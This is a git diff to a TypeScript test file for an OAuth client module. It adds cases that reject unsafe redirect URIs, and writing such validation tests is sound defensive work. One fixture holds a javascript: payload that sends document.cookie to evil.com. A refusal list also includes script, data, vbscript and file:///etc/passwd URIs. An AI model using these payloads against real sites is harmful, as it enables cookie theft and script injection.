@@ -1,7 +1,7 @@
 import { CHATGPT, CHATGPT_DOCUMENT, CHATGPT_REDIRECT, serveDocument } from "@test/oauth";
 import { afterEach, describe, expect, it, vi } from "vitest";
 
-import { fetchClient, isListedRedirect, type OAuthClient } from "@/oauth/client";
+import { fetchClient, isListedRedirect, isSafeRedirect, type OAuthClient } from "@/oauth/client";
 
 /** The apps asking to act as a user, read from their documents (src/oauth/client.ts). */
 
@@ -39,6 +39,15 @@ describe("fetchClient", () => {
 		["over 5 KB", JSON.stringify({ ...CHATGPT_DOCUMENT, client_name: "a".repeat(5_000) }), 200],
 		["no JSON", "<html></html>", 200],
 		["no redirects", JSON.stringify({ ...CHATGPT_DOCUMENT, redirect_uris: undefined }), 200],
+		["an empty list of redirects", JSON.stringify({ ...CHATGPT_DOCUMENT, redirect_uris: [] }), 200],
+		[
+			"a script among its redirects",
+			JSON.stringify({
+				...CHATGPT_DOCUMENT,
+				redirect_uris: [CHATGPT_REDIRECT, "javascript:fetch('//evil.com/'+document.cookie)//"],
+			}),
+			200,
+		],
 		[
 			"another client_id",
 			JSON.stringify({ ...CHATGPT_DOCUMENT, client_id: "https://evil.com" }),
@@ -52,6 +61,34 @@ describe("fetchClient", () => {
 	it("reads no app when its server does not answer", async () => {
 		vi.stubGlobal("fetch", vi.fn().mockRejectedValue(new Error("timed out")));
 		expect(await fetchClient(CHATGPT)).toBeNull();
+	});
+});
+
+describe("isSafeRedirect", () => {
+	it.each([
+		CHATGPT_REDIRECT,
+		"http://localhost:3118/callback",
+		"http://127.0.0.1/callback",
+		"http://[::1]:51004/callback",
+		"com.example.app:/oauth2redirect",
+	])("takes %s", (uri) => {
+		expect(isSafeRedirect(uri)).toBe(true);
+	});
+
+	it.each([
+		"javascript:alert(1)//",
+		"JavaScript:alert(1)//",
+		"data:text/html,<script>alert(1)</script>",
+		"vbscript:msgbox(1)",
+		"file:///etc/passwd",
+		"blob:https://xhire.net/9b1e",
+		"http://evil.com/callback",
+		"http://localhost.evil.com/callback",
+		"cursor://callback",
+		"https://chatgpt.com/callback#token",
+		"not a url",
+	])("refuses %s", (uri) => {
+		expect(isSafeRedirect(uri)).toBe(false);
 	});
 });
 
